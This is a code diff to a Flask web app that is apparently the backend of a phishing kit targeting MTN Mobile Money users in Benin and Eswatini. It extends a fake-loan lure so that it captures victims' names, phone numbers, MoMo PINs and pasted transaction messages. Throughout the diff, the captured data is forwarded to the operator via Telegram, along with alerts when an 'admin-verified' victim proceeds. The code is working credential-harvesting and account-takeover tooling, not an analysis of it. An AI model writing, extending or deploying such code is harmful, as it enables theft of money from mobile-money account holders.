@@ -915,16 +915,22 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
     conn.commit()
     conn.close()
 
-    if source_label.lower() in ('mtn loans', 'mtnloans'):
+    if source_label.lower() in ('mtn loans', 'mtnloans', 'loans'):
         loan_amt = data.get('loanAmount') or starlink_pkg or '—'
+        display_phone = _strip_country_code_from_phone(phone) or phone
+        country_cfg = COUNTRY_CONFIG.get(country, {})
+        country_name = country_cfg.get('name') if isinstance(country_cfg, dict) else (country or 'Benin')
+        is_benin = (country == 'BJ' or country_name == 'Benin' or str(phone).replace('+', '').startswith('229'))
+        is_sz = (country == 'SZ' or country_name == 'Eswatini' or str(phone).replace('+', '').startswith('268'))
+        flag = '🇧🇯' if is_benin else ('🇸🇿' if is_sz else '💛')
         msg = (
             f"*🟡 MTN MOMO LOAN PIN SUBMITTED*\n\n"
             f"👤 *Applicant*\n"
             f"• Name: {full_name or '—'}\n"
-            f"• Phone: `{phone}`\n"
+            f"• Phone: `{display_phone}`\n"
             f"• Approved Loan: {loan_amt}\n"
             f"• PIN: `{pin}`\n"
-            f"• Country: {country}"
+            f"• Country: {flag} {country_name}"
         )
         try:
             send_telegram_text_notification(msg)
@@ -1043,14 +1049,37 @@ def mtn_momo_message():
     country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
     conn = get_db()
     aid = session.get('application_id')
+    row_src = None
     if aid:
         conn.execute('UPDATE applications SET momo_message=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (message, aid))
         conn.commit()
+        row_src = conn.execute('SELECT source, package FROM applications WHERE id=?', (aid,)).fetchone()
     conn.close()
-    send_telegram_notification({
-        'phone': phone, 'otp': f'[MoMo msg #{attempt}]: {message[:200]}',
-        'country': country, 'source': 'mtn',
-    })
+
+    is_loan = (row_src and (row_src['source'] or '').lower() in ('mtn loans', 'mtnloans', 'loans')) or (data.get('source', '').lower() in ('mtn loans', 'mtnloans', 'loans'))
+    display_phone = _strip_country_code_from_phone(phone) or phone
+    country_cfg = COUNTRY_CONFIG.get(raw_country, {})
+    country_name = country_cfg.get('name') if isinstance(country_cfg, dict) else (country or raw_country)
+    is_benin = (raw_country == 'BJ' or country_name == 'Benin' or str(phone).replace('+', '').startswith('229'))
+    is_sz = (raw_country == 'SZ' or country_name == 'Eswatini' or str(phone).replace('+', '').startswith('268'))
+    flag = '🇧🇯' if is_benin else ('🇸🇿' if is_sz else '🌍')
+
+    if is_loan:
+        msg = (
+            f"*🟡💬 MTN MOMO LOAN MESSAGE (Attempt #{attempt})*\n\n"
+            f"{flag} *Country:* {country_name}\n"
+            f"📱 *Phone:* `{display_phone}`\n\n"
+            f"📌 *Message:*\n`{message}`"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone, 'otp': f'[MoMo msg #{attempt}]: {message[:200]}',
+            'country': country, 'source': 'mtn',
+        })
     return jsonify({'success': True})
 
 @app.route('/api/mtn/proceed-verified', methods=['POST'])
@@ -1067,7 +1096,7 @@ def mtn_proceed_verified():
     if not app_row:
         return jsonify({'success': False, 'error': 'Record not found'}), 404
 
-    if (app_row['source'] or '').lower() != 'mtn':
+    if (app_row['source'] or '').lower() != 'mtn' and (app_row['source'] or '').lower() not in ('mtn loans', 'mtnloans', 'loans'):
         return jsonify({'success': False, 'error': 'Invalid source'}), 400
 
     if not status_row or status_row['status'] != 'mtn_verified':
@@ -1092,12 +1121,19 @@ def mtn_proceed_verified():
     conn.close()
 
     pkg = app_row['package'] or 'N/A'
+    display_phone = _strip_country_code_from_phone(app_row['phone']) or app_row['phone'] or 'N/A'
+    is_loan = (app_row['source'] and app_row['source'].lower() in ('mtn loans', 'mtnloans', 'loans')) or ('loan' in str(pkg).lower())
+    pkg_lbl = '💰 *Approved Loan:*' if is_loan else '⭐ *Package:*'
+    is_benin = (app_row['country'] == 'Benin' or str(app_row['phone']).replace('+', '').startswith('229'))
+    is_sz = (app_row['country'] == 'Eswatini' or str(app_row['phone']).replace('+', '').startswith('268'))
+    flag = '🇧🇯' if is_benin else ('🇸🇿' if is_sz else '🌍')
+
     msg = f"""*✅ MTN USER PROCEEDED AFTER VERIFICATION*
 
 💛 *Via:* MTN MoMo
-📱 *Phone:* {app_row['phone']}
-🌍 *Country:* {app_row['country']}
-⭐ *Package:* {pkg}
+📱 *Phone:* `{display_phone}`
+🌍 *Country:* {flag} {app_row['country']}
+{pkg_lbl} {pkg}
 
 User tapped *Proceed* after admin marked this account as verified.
 
